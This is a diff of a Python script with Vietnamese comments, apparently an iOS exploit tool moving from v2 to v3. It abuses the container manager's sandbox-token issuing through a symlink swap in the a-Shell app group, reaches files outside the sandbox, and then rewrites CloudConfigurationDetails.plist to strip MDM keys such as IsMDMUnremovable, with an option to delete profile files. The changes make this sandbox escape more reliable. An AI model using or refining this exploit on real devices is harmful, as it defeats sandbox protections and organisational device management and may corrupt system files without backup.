@@ -1,37 +1,42 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-mdm_fix.py v2 — nghiên cứu MDM trên thiết bị của bạn.
+mdm_fix.py v3 — nghiên cứu MDM trên thiết bị của bạn.
 
-Sửa v2 so với v1:
-  1. DEFAULT_PLIST → SystemGroup (worse_query mở được)
-     Target mobile/Library là đất hotd0g — KHÔNG mở được từ a-Shell
-  2. grant() verify token (_grant_opens) sau consume
-     → không còn báo "grant OK" sai khi token không cover được path
-  3. path_exists() phân biệt ENOENT vs EPERM
-  4. --try-mobile-library flag để test path mobile/Library (dự kiến FAIL)
-  5. Cảnh báo rõ: EXTERNAL_DIRS đều ngoài worse_query
+Sửa v3 so với v2:
+  A. _cleanup() an toàn:
+     - Chỉ unlink symlink (do mình tạo)
+     - Library/Caches là dir thật -> rename sang .wq-saved-<ts>, KHÔNG xoá
+     - Ghi marker file để phục hồi nếu crash giữa swap
+     - _prepare_swap() dời dir thật trước khi symlink
+  B. _grant_opens_strict():
+     - Chỉ trả True khi open() thực sự thành công
+     - ENOENT, EPERM, EACCES → False hết
+     - Không còn báo "grant OK" sai
+  C. Quản lý bộ nhớ native:
+     - container_copy_sandbox_token → c_void_p + libc.free
+     - container_copy_path → c_void_p + libc.free
+     - xpc_string_create → KHÔNG xpc_release (tránh double-free với private API)
 
-Không backup. Chỉ dùng trên thiết bị bạn sở hữu hợp pháp.
+Target mặc định: SystemGroup (worse_query mở được)
+Target mobile/Library: ngoài worse_query, dùng --try-mobile-library để test.
+
+Không backup file đích. Chỉ dùng trên thiết bị bạn sở hữu hợp pháp.
 """
 
-import os, sys, ctypes, shutil, plistlib, argparse
+import os, sys, ctypes, shutil, plistlib, argparse, time
 
 GROUP_ID = "group.AsheKube.a-Shell"
-APPNAME_FALLBACK = None       # resolve_appname tự dò UUID
 _APPNAME = None
 CACHES = None
 FLAGS = [("std", 0x0000008000000000), ("legacy", 0x0000008100000000)]
 
-# Target ĐÚNG — SystemGroup (worse_query mở được)
 DEFAULT_PLIST = (
     "/private/var/containers/Shared/SystemGroup/"
     "systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles/"
     "CloudConfigurationDetails.plist"
 )
 
-# Target SAI — mobile/Library (đất hotd0g, không port được từ a-Shell)
-# Dùng --try-mobile-library để thử, sẽ fail ở grant verify
 MOBILE_LIBRARY_PATH = (
     "/private/var/mobile/Library/ConfigurationProfiles/"
     "CloudConfigurationDetails.plist"
@@ -53,10 +58,6 @@ KEEP_CC = {
 UNREMOVABLE_KEY = "IsMDMUnremovable"
 CLOUD_KEY = "CloudConfiguration"
 
-# Các thư mục ngoài worse_query — sẽ fail tất cả
-# - /private/var/mobile/Library/* — đất hotd0g
-# - /private/var/db/* — root-owned
-# - /private/var/root/* — root-owned
 EXTERNAL_DIRS = [
     "/private/var/mobile/Library/ConfigurationProfiles",
     "/private/var/mobile/Library/Managed Preferences",
@@ -70,6 +71,31 @@ STUB_SUFFIXES = (".stub",)
 
 TRACE = False
 
+# ---------- FIX A: trạng thái Caches swap an toàn ----------
+_CACHES_SAVED_PATH = None
+_MARKER_NAME = ".wq_caches_swap_marker"
+
+def _marker_path():
+    if not CACHES:
+        return None
+    return os.path.join(os.path.dirname(CACHES), _MARKER_NAME)
+
+def _find_saved_caches():
+    """Tìm .wq-saved-* còn sót từ lần chạy trước."""
+    if not CACHES:
+        return None
+    parent = os.path.dirname(CACHES)
+    base = os.path.basename(CACHES)
+    try:
+        for name in sorted(os.listdir(parent)):
+            if name.startswith(base + ".wq-saved-"):
+                full = os.path.join(parent, name)
+                if os.path.isdir(full) and not os.path.islink(full):
+                    return full
+    except OSError:
+        pass
+    return None
+
 def trace(msg):
     if TRACE:
         print(f"[TRACE] {msg}", flush=True)
@@ -77,15 +103,17 @@ def trace(msg):
 def action(msg):
     print(f"[ACTION] {msg}", flush=True)
 
-_cm = _xpc = _sb = None
+_cm = _xpc = _sb = _libc = None
 
 def _load():
-    global _cm, _xpc, _sb
+    global _cm, _xpc, _sb, _libc
     if _cm is not None:
         return
     _cm = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
     _xpc = ctypes.CDLL("/usr/lib/system/libxpc.dylib")
     _sb = ctypes.CDLL("/usr/lib/system/libsystem_sandbox.dylib")
+    _libc = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
+
     _cm.container_query_create.restype = ctypes.c_void_p
     _cm.container_query_create.argtypes = []
     _cm.container_query_set_class.restype = None
@@ -100,40 +128,73 @@ def _load():
     _cm.container_query_get_single_result.argtypes = [ctypes.c_void_p]
     _cm.container_query_free.restype = None
     _cm.container_query_free.argtypes = [ctypes.c_void_p]
-    _cm.container_copy_sandbox_token.restype = ctypes.c_char_p
+
+    # FIX C: c_void_p + free() sau khi copy bytes
+    _cm.container_copy_sandbox_token.restype = ctypes.c_void_p
     _cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p]
     if hasattr(_cm, "container_copy_path"):
-        _cm.container_copy_path.restype = ctypes.c_char_p
+        _cm.container_copy_path.restype = ctypes.c_void_p
         _cm.container_copy_path.argtypes = [ctypes.c_void_p]
+
     _xpc.xpc_string_create.restype = ctypes.c_void_p
     _xpc.xpc_string_create.argtypes = [ctypes.c_char_p]
+    # KHÔNG khai báo xpc_release - tránh double-free risk (xem comment dưới)
+
     _sb.sandbox_extension_consume.restype = ctypes.c_int64
     _sb.sandbox_extension_consume.argtypes = [ctypes.c_char_p]
     _sb.sandbox_extension_release.restype = ctypes.c_int
     _sb.sandbox_extension_release.argtypes = [ctypes.c_int64]
+
+    _libc.free.restype = None
+    _libc.free.argtypes = [ctypes.c_void_p]
+
+def _copy_token_bytes(result):
+    """Lấy sandbox token + free() native buffer. FIX C."""
+    if _cm is None or _libc is None:
+        return None
+    tok_ptr = _cm.container_copy_sandbox_token(result)
+    if not tok_ptr:
+        return None
+    try:
+        return ctypes.string_at(tok_ptr)
+    finally:
+        _libc.free(tok_ptr)
+
+def _copy_path_bytes(result):
+    """Lấy container path + free() native buffer. FIX C."""
+    if not hasattr(_cm, "container_copy_path") or _libc is None:
+        return None
+    p_ptr = _cm.container_copy_path(result)
+    if not p_ptr:
+        return None
+    try:
+        return ctypes.string_at(p_ptr)
+    finally:
+        _libc.free(p_ptr)
 
 def resolve_appname():
     global _APPNAME, CACHES
     if _APPNAME is not None:
         return _APPNAME
     _load()
-    copy_path = getattr(_cm, "container_copy_path", None)
-    if copy_path is None:
-        trace("container_copy_path not available")
+    if not hasattr(_cm, "container_copy_path"):
         return None
     for fl in (0x0000008000000000, 0x0000008100000000, 0):
         q = _cm.container_query_create()
         if not q:
             continue
+        ident = _xpc.xpc_string_create(GROUP_ID.encode())
+        if not ident:
+            _cm.container_query_free(q)
+            continue
         try:
-            ident = _xpc.xpc_string_create(GROUP_ID.encode())
             _cm.container_query_set_class(q, 7)
             _cm.container_query_set_group_identifiers(q, ident)
             _cm.container_query_operation_set_part(q, 3)
             _cm.container_query_operation_set_flags(q, fl)
             r = _cm.container_query_get_single_result(q)
             if r:
-                p = copy_path(r)
+                p = _copy_path_bytes(r)
                 if p:
                     path = p.decode()
                     if path.startswith("/var/"):
@@ -144,53 +205,121 @@ def resolve_appname():
                     return _APPNAME
         finally:
             _cm.container_query_free(q)
-    if APPNAME_FALLBACK and os.path.isdir(APPNAME_FALLBACK):
-        _APPNAME = APPNAME_FALLBACK
-        CACHES = f"{_APPNAME}/Library/Caches"
-        trace(f"fallback AppGroup path: {_APPNAME}")
-        return _APPNAME
+            # FIX C: không xpc_release ident - xem ghi chú cuối file
     trace("cannot resolve AppGroup")
     return None
 
+# ============================================================
+# FIX A: _cleanup + _prepare_swap an toàn
+# ============================================================
+
 def _cleanup():
+    """
+    FIX A: Chỉ unlink symlink, KHÔNG rmtree dir thật.
+    Khôi phục .wq-saved-* nếu Caches đã bị dời.
+    """
+    global _CACHES_SAVED_PATH
     if not CACHES:
         return
+    # 1. Chỉ unlink symlink do mình tạo
     try:
         if os.path.islink(CACHES):
             os.unlink(CACHES)
-        elif os.path.isdir(CACHES):
-            shutil.rmtree(CACHES)
-        elif os.path.exists(CACHES):
-            os.unlink(CACHES)
-        os.makedirs(os.path.dirname(CACHES), exist_ok=True)
+            trace(f"cleanup: unlinked symlink {CACHES}")
+    except OSError as e:
+        trace(f"cleanup unlink: {e}")
+    # 2. Khôi phục saved dir nếu Caches đang trống
+    saved = _CACHES_SAVED_PATH or _find_saved_caches()
+    if saved and os.path.isdir(saved):
+        try:
+            if not os.path.lexists(CACHES):
+                os.rename(saved, CACHES)
+                trace(f"cleanup: restored {saved} -> {CACHES}")
+                _CACHES_SAVED_PATH = None
+        except OSError as e:
+            trace(f"cleanup restore: {e}")
+    # 3. Xoá marker (chỉ khi Caches đã ổn)
+    marker = _marker_path()
+    try:
+        if marker and os.path.exists(marker) and not os.path.islink(CACHES):
+            os.unlink(marker)
     except OSError:
         pass
 
-def _grant_opens(path):
+def _prepare_swap(target):
     """
-    VERIFY token thật sự mở path — giống WQAccess.m wq_grant_opens.
-    Trả về:
-      True  = path mở được (hoặc path không tồn tại nhưng token OK)
-      False = sandbox EPERM — token không cover path
+    FIX A: Chuẩn bị symlink Caches -> target.
+    - Nếu Caches là dir thật: rename sang .wq-saved-<ts> (KHÔNG xoá)
+    - Nếu Caches là symlink cũ: unlink
+    - Ghi marker để phục hồi nếu crash
     """
+    global _CACHES_SAVED_PATH
+    _cleanup()
     try:
-        fd = os.open(path, os.O_RDONLY | os.O_NOFOLLOW | os.O_NONBLOCK)
-        os.close(fd)
-        return True
-    except PermissionError as e:
-        if e.errno == 1:  # EPERM = sandbox deny
-            trace(f"_grant_opens: EPERM (sandbox) {path}")
+        os.makedirs(os.path.dirname(CACHES), exist_ok=True)
+    except OSError:
+        return False
+    # Dir thật → rename (không xoá)
+    if os.path.isdir(CACHES) and not os.path.islink(CACHES):
+        ts = int(time.time() * 1000)
+        saved = f"{CACHES}.wq-saved-{ts}"
+        try:
+            os.rename(CACHES, saved)
+            _CACHES_SAVED_PATH = saved
+            marker = _marker_path()
+            try:
+                with open(marker, "w") as f:
+                    f.write(saved)
+            except OSError:
+                pass
+            trace(f"prepare: moved real Caches -> {saved}")
+        except OSError as e:
+            trace(f"prepare: rename fail {e}")
             return False
-        # EACCES = unix perm, không phải sandbox → token OK
-        trace(f"_grant_opens: EACCES (unix perm — token OK) {path}")
-        return True
-    except FileNotFoundError:
-        # ENOENT — path không tồn tại. Token có thể OK, để op sau báo lỗi
-        trace(f"_grant_opens: ENOENT {path}")
+    # Symlink
+    try:
+        os.symlink(target, CACHES)
+        trace(f"prepare: symlink {CACHES} -> {target}")
         return True
     except OSError as e:
-        trace(f"_grant_opens: OSError {e}")
+        trace(f"prepare: symlink fail {e}")
+        # Nếu đã dời mà symlink fail → khôi phục
+        if _CACHES_SAVED_PATH and os.path.isdir(_CACHES_SAVED_PATH):
+            try:
+                os.rename(_CACHES_SAVED_PATH, CACHES)
+                _CACHES_SAVED_PATH = None
+            except OSError:
+                pass
         return False
+
+# ============================================================
+# FIX B: _grant_opens_strict — chỉ True nếu open() thành công
+# ============================================================
+
+def _grant_opens_strict(path):
+    """
+    FIX B: Verify token THẬT SỰ mở được path.
+    Chỉ trả True nếu os.open(path, O_RDONLY) thành công.
+    ENOENT/EPERM/EACCES/OSError khác → False (strict).
+    """
+    try:
+        fd = os.open(path, os.O_RDONLY)
+        os.close(fd)
+        trace(f"_grant_opens_strict: OK {path}")
+        return True
+    except PermissionError as e:
+        trace(f"_grant_opens_strict: PERM errno={e.errno} {path}")
+        return False
+    except FileNotFoundError:
+        trace(f"_grant_opens_strict: ENOENT {path}")
+        return False
+    except OSError as e:
+        trace(f"_grant_opens_strict: OSError {e} {path}")
+        return False
+
+# ============================================================
+# grant với FIX A + B + C
+# ============================================================
 
 def grant(path):
     trace(f"grant start: {path}")
@@ -204,37 +333,46 @@ def grant(path):
     if not os.path.isdir(_APPNAME):
         trace(f"AppGroup path not dir: {_APPNAME}")
         return None
+
     for _name, fl in FLAGS:
-        try:
-            _cleanup()
-            os.symlink(path, CACHES)
-        except OSError as e:
-            trace(f"symlink fail: {e}")
+        if not _prepare_swap(path):
             continue
-        q = _cm.container_query_create()
-        if q:
+        try:
+            q = _cm.container_query_create()
+            if not q:
+                continue
             ident = _xpc.xpc_string_create(GROUP_ID.encode())
-            _cm.container_query_set_class(q, 7)
-            _cm.container_query_set_group_identifiers(q, ident)
-            _cm.container_query_operation_set_part(q, 3)
-            _cm.container_query_operation_set_flags(q, fl)
-            r = _cm.container_query_get_single_result(q)
-            tok = _cm.container_copy_sandbox_token(r) if r else None
-            _cm.container_query_free(q)
-            if tok:
+            if not ident:
+                _cm.container_query_free(q)
+                continue
+            try:
+                _cm.container_query_set_class(q, 7)
+                _cm.container_query_set_group_identifiers(q, ident)
+                _cm.container_query_operation_set_part(q, 3)
+                _cm.container_query_operation_set_flags(q, fl)
+                r = _cm.container_query_get_single_result(q)
+                if not r:
+                    trace(f"grant: no result fl=0x{fl:x}")
+                    continue
+                tok = _copy_token_bytes(r)
+                if not tok:
+                    trace(f"grant: no token fl=0x{fl:x}")
+                    continue
                 h = _sb.sandbox_extension_consume(tok)
-                _cleanup()
-                if h >= 0:
-                    # VERIFY: token phải thực sự mở được path
-                    if _grant_opens(path):
-                        trace(f"grant OK + verified: {path} h={h} (fl=0x{fl:x})")
-                        return h
-                    else:
-                        trace(f"grant: token (fl=0x{fl:x}) KHÔNG mở được {path}, thử flag khác")
-                        _sb.sandbox_extension_release(h)
-                        continue
-        _cleanup()
-    trace(f"grant FAIL: {path} (thử hết {len(FLAGS)} flags)")
+                if h < 0:
+                    trace(f"grant: consume h={h} fl=0x{fl:x}")
+                    continue
+                # FIX B: strict verify — chỉ chấp nhận nếu open() OK
+                if _grant_opens_strict(path):
+                    trace(f"grant OK: h={h} fl=0x{fl:x}")
+                    return h
+                trace(f"grant: token fl=0x{fl:x} KHÔNG mở được {path}")
+                _sb.sandbox_extension_release(h)
+            finally:
+                _cm.container_query_free(q)
+        finally:
+            _cleanup()
+    trace(f"grant FAIL: {path} (đã thử {len(FLAGS)} flags)")
     return None
 
 def release(h):
@@ -286,7 +424,6 @@ def write_bytes(path, data):
     return atomic_write_bytes(path, data)
 
 def path_exists(path):
-    """Trả về True/False, trace rõ ENOENT vs EPERM"""
     trace(f"path_exists: {path}")
     parent = os.path.dirname(os.path.abspath(path))
     h = grant(parent)
@@ -299,13 +436,10 @@ def path_exists(path):
             trace(f"path_exists {path} -> True")
             return True
         except FileNotFoundError:
-            trace(f"path_exists {path} -> False (ENOENT — không tồn tại)")
+            trace(f"path_exists {path} -> False (ENOENT)")
             return False
         except PermissionError as e:
-            if e.errno == 1:
-                trace(f"path_exists {path} -> False (EPERM — sandbox vẫn chặn)")
-            else:
-                trace(f"path_exists {path} -> False (EACCES — unix perm)")
+            trace(f"path_exists {path} -> False (PERM errno={e.errno})")
             return False
         except OSError as e:
             trace(f"path_exists {path} -> False (OSError {e})")
@@ -397,9 +531,7 @@ def find_target_dicts(root):
     return targets
 
 def whitelist_dict(d, keep_map):
-    removed = []
-    added = []
-    changed = []
+    removed, added, changed = [], [], []
     for k in list(d.keys()):
         if k not in keep_map:
             removed.append(k)
@@ -531,9 +663,7 @@ def phase2_whitelist(path, root, raw_current, dry_run=False):
         return {"status": "FAILED", "reason": "no_target", "verify": None}
 
     print(f"\n[*] Tìm thấy {len(targets)} dict target:")
-    total_removed = {}
-    total_added = {}
-    total_changed = {}
+    total_removed, total_added, total_changed = {}, {}, {}
     for d, label in targets:
         print(f"\n  --- {label} ({len(d)} key hiện có) ---")
         print(f"      key hiện có: {list(d.keys())}")
@@ -595,23 +725,21 @@ def phase3_external(dry_run=False, clean=False):
     print("\n" + "=" * 60)
     print("[PHASE 3] FILE BÊN NGOÀI")
     print("=" * 60)
-    print("[!] LƯU Ý: tất cả đường dẫn dưới đây NGOÀI worse_query:")
-    print("    - /private/var/mobile/Library/* — đất hotd0g (không port được từ a-Shell)")
+    print("[!] Tất cả đường dẫn dưới đây NGOÀI worse_query:")
+    print("    - /private/var/mobile/Library/* — đất hotd0g")
     print("    - /private/var/db/* — root-owned")
     print("    - /private/var/root/* — root-owned")
-    print("    → tất cả sẽ fail 'không tồn tại/không grant được'")
-    print("[*] Đây là thông tin tham khảo, không mong đợi tìm thấy gì.\n")
+    print("    → tất cả sẽ fail 'không tồn tại/không grant được'\n")
     action(f"PHASE 3 bắt đầu: clean={clean} dry_run={dry_run}")
     if not clean:
-        print("[*] Chế độ LIỆT KÊ (chưa xoá gì). Thêm --clean-external để xoá.")
+        print("[*] Chế độ LIỆT KÊ (chưa xoá). Thêm --clean-external để xoá.")
     else:
-        print("[*] Chế độ CLEAN — sẽ xoá .stub và file dưới Store/ (trừ CloudConfigurationDetails.plist).")
+        print("[*] Chế độ CLEAN — sẽ xoá .stub và file dưới Store/.")
     if dry_run:
         print("[*] DRY-RUN: không ghi/xoá gì.")
 
     summary = {"listed": {}, "deleted": [], "errors": []}
-    stub_targets = []
-    store_candidates = []
+    stub_targets, store_candidates = [], []
 
     for base in EXTERNAL_DIRS:
         print(f"\n=== {base} ===")
@@ -651,7 +779,7 @@ def phase3_external(dry_run=False, clean=False):
         print("    (không có)")
 
     if not clean:
-        print("\n[*] Chưa xoá gì. Chạy lại với --clean-external để xoá.")
+        print("\n[*] Chưa xoá. Chạy lại với --clean-external để xoá.")
         return summary
 
     for p in stub_targets + store_candidates:
@@ -760,7 +888,7 @@ def main():
     ap.add_argument("--skip-external", action="store_true", help="bỏ qua Phase 3")
     ap.add_argument("--clean-external", action="store_true", help="Phase 3 xoá")
     ap.add_argument("--try-mobile-library", action="store_true",
-                    help="thử target mobile/Library (dự kiến FAIL — ngoài worse_query)")
+                    help="thử target mobile/Library (dự kiến FAIL)")
     ap.add_argument("--trace", action="store_true", help="in chi tiết")
     args = ap.parse_args()
 
